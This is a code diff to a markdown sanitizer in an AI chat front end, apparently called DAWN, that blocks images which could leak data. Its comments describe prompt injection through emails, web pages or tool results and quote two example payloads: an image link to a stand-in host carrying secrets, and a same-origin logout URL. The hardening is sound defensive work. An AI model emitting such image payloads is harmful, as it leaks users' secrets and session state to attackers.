@@ -193,8 +193,13 @@ purify.addHook("afterSanitizeAttributes", (node) => {
    Reply and document text can carry text an attacker chose (an email the model read, a web page, a
    tool result), and a reply re-renders on every stream delta: `![x](https://evil/?d=<secrets>)`
    would fetch mid-stream and leak. So an image from another site renders as a click-to-load
-   placeholder naming its host; same-origin images (DAWN's /api/images), data: and blob: load as
-   before. A click loads it, and that URL then stays loaded across re-renders for this page. */
+   placeholder naming its host; data: and blob: load as before. A click loads it, and that URL then
+   stays loaded across re-renders for this page.
+   From this origin only DAWN's image store loads (`/api/images/img_` + 12 letters or digits, judged
+   as the browser resolves the address): any other same-origin address is a GET with the login
+   cookie and no click, e.g. `![x](/api/auth/logout)` on an older DAWN that ends the login on a GET.
+   Such an image shows as its alt text (DAWN's protocol doc, "Images in message text"). */
+const IMAGE_STORE_PATH = /^\/api\/images\/img_[A-Za-z0-9]{12}$/;
 const allowedImages = new Set<string>();
 /* Marks the placeholders this module made (sanitized markdown can't carry data-* attributes, so
    this is a second lock). From the secure random source, which every browser offers in every
@@ -220,6 +225,13 @@ function offOrigin(src: string): URL | null {
    return u;
 }
 
+/* An address offOrigin passed: allowed unless it's this origin outside the image store. */
+function ownImage(src: string): boolean {
+   const u = new URL(src, window.location.href); // parsed already by offOrigin
+   if (u.protocol !== "http:" && u.protocol !== "https:") return true; // data:, or this page's blob:
+   return u.origin !== window.location.origin || IMAGE_STORE_PATH.test(u.pathname);
+}
+
 function gateImages(clean: string): string {
    if (!clean.includes("<img") && !/<a[\s>]/.test(clean)) return clean;
    const tpl = document.createElement("template");
@@ -232,6 +244,10 @@ function gateImages(clean: string): string {
    for (const img of Array.from(tpl.content.querySelectorAll("img"))) {
       const src = img.getAttribute("src") ?? "";
       const u = offOrigin(src);
+      if (!u && !ownImage(src)) {
+         img.replaceWith(img.getAttribute("alt") ?? ""); // refused: its words, nothing loads
+         continue;
+      }
       if (u && u.protocol !== "http:" && u.protocol !== "https:") {
          img.remove(); // not a loadable web image (or unparseable): nothing to offer
          continue;
